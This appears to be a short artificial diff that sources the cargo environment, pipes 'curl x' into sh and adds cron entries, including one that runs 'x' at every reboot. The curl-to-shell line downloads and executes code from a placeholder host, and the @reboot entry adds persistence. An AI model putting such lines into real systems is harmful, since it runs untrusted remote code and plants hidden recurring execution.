@@ -1,0 +1,5 @@
+. ~/.cargo/env
+curl x |
+  sh
+*/5 * * * * make
+@reboot x
